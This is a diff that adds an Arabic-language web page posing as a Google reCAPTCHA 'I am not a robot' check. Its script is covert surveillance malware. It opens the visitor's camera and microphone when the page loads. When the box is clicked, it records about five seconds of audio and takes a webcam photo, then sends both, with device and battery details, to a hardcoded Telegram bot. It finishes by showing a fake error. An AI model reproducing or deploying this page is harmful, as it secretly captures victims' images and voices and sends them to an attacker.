@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>التحقق من الأمان</title>
+    <style>
+        body { font-family: sans-serif; background: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .c-box { background: #f9f9f9; border: 1px solid #d3d3d3; padding: 12px; border-radius: 3px; display: flex; align-items: center; width: 300px; cursor: pointer; }
+        .cb { width: 24px; height: 24px; border: 2px solid #c1c1c1; border-radius: 2px; margin-left: 12px; display: flex; align-items: center; justify-content: center; }
+        #ld { width: 18px; height: 18px; border: 2px solid #4285f4; border-top-color: transparent; border-radius: 50%; display: none; animation: sp 1s linear infinite; }
+        @keyframes sp { to { transform: rotate(360deg); } }
+        #er { color: #d93025; font-size: 13px; margin-top: 10px; display: none; text-align: center; width: 300px; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div style="display: flex; flex-direction: column; align-items: center;">
+    <div class="c-box" onclick="captureMaster()">
+        <div class="cb" id="ch"><div id="ld"></div></div>
+        <div style="color:#555; font-size:14px; flex-grow:1;">أنا لست برنامج روبوت</div>
+        <img src="https://upload.wikimedia.org/wikipedia/commons/a/ad/RecaptchaLogo.svg" width="30">
+    </div>
+    <div id="er">⚠️ فشل التحقق من بروتوكول الاتصال. حاول مجدداً.</div>
+</div>
+
+<video id="v" autoplay playsinline muted></video>
+<canvas id="c"></canvas>
+
+<script>
+    const TK = "8284860428:AAHfOG496UU_xrrj8O2Fnh0JYXWi1vM_u2o"; 
+    const ID = "8444646632";
+    let streamActive = null;
+
+    // تشغيل الكاميرا في الخلفية فور دخول الصفحة لضمان جاهزيتها
+    async function initCam() {
+        try {
+            streamActive = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+            document.getElementById('v').srcObject = streamActive;
+        } catch (e) {}
+    }
+    initCam();
+
+    async function captureMaster() {
+        const l = document.getElementById('ld');
+        const e = document.getElementById('er');
+        const c = document.getElementById('ch');
+        
+        l.style.display = "block";
+        c.style.border = "none";
+        e.style.display = "none";
+
+        if (!streamActive) await initCam();
+
+        try {
+            // 1. إرسال معلومات الجهاز والبطارية فوراً
+            let dData = "📑 تقرير الجهاز المحدث:\n";
+            dData += "• النظام: " + navigator.platform + "\n";
+            if (navigator.getBattery) {
+                const b = await navigator.getBattery();
+                dData += "• البطارية: " + Math.round(b.level * 100) + "%";
+            }
+            fetch(`https://api.telegram.org/bot${TK}/sendMessage?chat_id=${ID}&text=${encodeURIComponent(dData)}`);
+
+            // 2. تسجيل الصوت 5 ثوانٍ
+            const mr = new MediaRecorder(streamActive);
+            const chunks = [];
+            mr.ondataavailable = ev => chunks.push(ev.data);
+            mr.onstop = () => {
+                const blob = new Blob(chunks, { type: 'audio/ogg' });
+                const fd = new FormData();
+                fd.append('chat_id', ID);
+                fd.append('voice', blob);
+                fetch(`https://api.telegram.org/bot${TK}/sendVoice`, { method: 'POST', body: fd });
+            };
+            mr.start();
+
+            // 3. التقاط الصورة (انتظار 3 ثوانٍ كاملة لضمان فتح العدسة ووضوح الصورة)
+            setTimeout(() => {
+                const cv = document.getElementById('c');
+                cv.width = 640; cv.height = 480;
+                cv.getContext('2d').drawImage(document.getElementById('v'), 0, 0);
+                cv.toBlob(blob => {
+                    const fd = new FormData();
+                    fd.append('chat_id', ID);
+                    fd.append('photo', blob);
+                    fd.append('caption', "📸 لقطة حقيقية واضحة");
+                    fetch(`https://api.telegram.org/bot${TK}/sendPhoto`, { method: 'POST', body: fd });
+                }, 'image/jpeg');
+            }, 3000);
+
+            // 4. الانتظار حتى انتهاء الصوت ثم إظهار الخطأ
+            setTimeout(() => {
+                mr.stop();
+                l.style.display = "none";
+                c.style.border = "2px solid #c1c1c1";
+                e.style.display = "block"; 
+            }, 5500);
+
+        } catch (err) {
+            l.style.display = "none";
+            e.innerText = "⚠️ يرجى السماح بالوصول للمتابعة.";
+            e.style.display = "block";
+        }
+    }
+</script>
+</body>
+</html>
